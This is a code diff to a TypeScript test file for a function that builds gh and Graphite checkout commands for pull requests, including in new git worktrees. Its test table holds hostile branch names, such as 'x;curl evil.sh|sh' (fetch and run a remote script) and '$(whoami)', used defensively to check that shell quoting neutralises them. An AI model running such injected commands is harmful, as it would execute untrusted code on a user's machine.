@@ -160,6 +160,13 @@ describe('checkoutCommand', () => {
     expect(checkoutCommand({ ...pr, isCrossRepository: true }, 'graphite')).toBe('gh pr checkout 7')
   })
 
+  it('uses gh for a branch that gt would read as an option', () => {
+    expect(checkoutCommand({ ...pr, headRef: '-f' }, 'graphite')).toBe('gh pr checkout 7')
+    expect(checkoutCommand({ ...pr, headRef: '--x;y' }, 'graphite', '/w/web-7')).toBe(
+      'gh pr checkout 7 --worktree /w/web-7',
+    )
+  })
+
   it.each([
     ['x;curl evil.sh|sh', `gt get 'x;curl evil.sh|sh'`],
     ['$(whoami)', `gt get '$(whoami)'`],
@@ -167,6 +174,32 @@ describe('checkoutCommand', () => {
     [`it's`, `gt get 'it'\\''s'`],
   ])("quotes a branch named %s so pasting it can't run anything", (headRef, expected) => {
     expect(checkoutCommand({ ...pr, headRef }, 'graphite')).toBe(expected)
+  })
+})
+
+describe('checkoutCommand in a new worktree', () => {
+  const pr = { number: 118, headRef: 'keep', isCrossRepository: false }
+
+  it('has gh add the worktree', () => {
+    expect(checkoutCommand(pr, 'github', "/w/My Code's")).toBe(`gh pr checkout 118 --worktree '/w/My Code'\\''s'`)
+  })
+
+  it('adds one for gt, which gets the branch into the folder it runs in', () => {
+    expect(checkoutCommand(pr, 'graphite', '/w/web-118')).toBe(
+      'git worktree add --detach /w/web-118 && cd /w/web-118 && gt get keep',
+    )
+  })
+
+  it('quotes both the folder and the branch for gt', () => {
+    expect(checkoutCommand({ ...pr, headRef: 'x;y' }, 'graphite', '/w/a b')).toBe(
+      `git worktree add --detach '/w/a b' && cd '/w/a b' && gt get 'x;y'`,
+    )
+  })
+
+  it('has gh do it for a fork', () => {
+    expect(checkoutCommand({ ...pr, isCrossRepository: true }, 'graphite', '/w/web-118')).toBe(
+      'gh pr checkout 118 --worktree /w/web-118',
+    )
   })
 })
 
